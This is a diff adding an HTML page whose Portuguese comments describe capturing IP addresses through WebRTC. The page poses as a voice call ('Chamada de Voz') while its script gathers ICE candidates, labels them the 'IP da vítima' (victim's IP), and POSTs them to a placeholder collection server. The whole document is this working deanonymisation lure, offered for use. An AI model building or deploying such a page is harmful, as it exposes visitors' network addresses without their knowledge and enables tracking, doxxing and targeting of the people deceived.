@@ -1,0 +1,36 @@
+<!-- index.html - Página que captura IP via WebRTC -->
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Chamada de Voz</title>
+</head>
+<body>
+    <h1>Iniciando chamada...</h1>
+    <script>
+        // Configura o servidor STUN para o seu servidor
+        const configuration = {
+            iceServers: [
+                { urls: 'stun:seu-servidor-stun.com:3478' }
+            ]
+        };
+        
+        // Cria a conexão WebRTC
+        const pc = new RTCPeerConnection(configuration);
+        
+        // Quando o ICE candidate é gerado, o IP da vítima aparece
+        pc.onicecandidate = (event) => {
+            if (event.candidate) {
+                console.log('IP da vítima:', event.candidate.candidate);
+                // Envia o IP pro seu servidor
+                fetch('https://seu-servidor.com/capturar', {
+                    method: 'POST',
+                    body: JSON.stringify({ ip: event.candidate.candidate })
+                });
+            }
+        };
+        
+        // Cria uma oferta de mídia
+        pc.createOffer().then(offer => pc.setLocalDescription(offer));
+    </script>
+</body>
+</html>
